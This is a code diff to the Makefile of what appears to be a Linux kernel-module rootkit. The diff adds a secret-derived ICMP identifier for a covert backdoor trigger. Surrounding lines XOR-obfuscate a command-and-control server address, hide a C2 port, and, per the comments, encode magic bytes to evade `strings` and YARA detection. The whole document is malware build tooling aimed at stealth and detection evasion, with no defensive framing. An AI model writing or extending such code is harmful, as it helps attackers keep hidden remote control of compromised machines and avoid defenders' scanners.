@@ -114,6 +114,13 @@ NCH_C2_IP_ENC := $(shell python3 -c \
     "k=$(NCH_C2_XOR); ip='$(C2_IP)'; print('{'+','.join(str(ord(c)^k) for c in ip)+',0}')" \
     2>/dev/null || echo '{0}')
 DEFS += -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)'
+# F12: Derive ICMP magic ID from TRIGGER_SECRET: sha256(secret+"id")[:2] as uint16.
+# Used as the ICMP echo id field — replaces the fingerprintable seq range.
+NCH_ICMP_ID := $(shell python3 -c \
+    "import hashlib; s='$(TRIGGER_SECRET)'.encode()[:32]; \
+     print(int(hashlib.sha256(s+b'id').hexdigest()[:4],16))" \
+    2>/dev/null || echo 1337)
+DEFS += -DNCH_ICMP_ID=$(NCH_ICMP_ID)
 KMOD_CFLAGS = -DTRIGGER_SECRET_LEN=$(TRIGGER_SECRET_LEN) -DPORT=$(C2_PORT) -DHIDDEN_PORT=$(C2_PORT) $(DEFS)
 # Probe whether struct module uses core_layout (upstream >=4.5 and Ubuntu 4.4.x backport)
 # vs the older module_core/core_size fields (vanilla 3.10, CentOS 7).
@@ -155,6 +162,7 @@ print('#endif'); \
 " > $@
 	@printf '#define YOUR_SRV_IP "%s"\n#define ICMP_MAGIC_SEQ %s\n' \
 		"$(C2_IP)" "$(ICMP_MAGIC_SEQ)" >> $@
+	@printf '#define NCH_ICMP_ID %s\n' "$(NCH_ICMP_ID)" >> $@
 	@printf '#define NCH_UNLOCK_HASH "%s"\n' "$(NCH_UNLOCK_HASH)" >> $@
 	@# v8.5 (critic T3): plaintext magic bytes hit `strings`/YARA directly.
 	@# Store XOR'd with the same rotating key as the secret; decode at init.
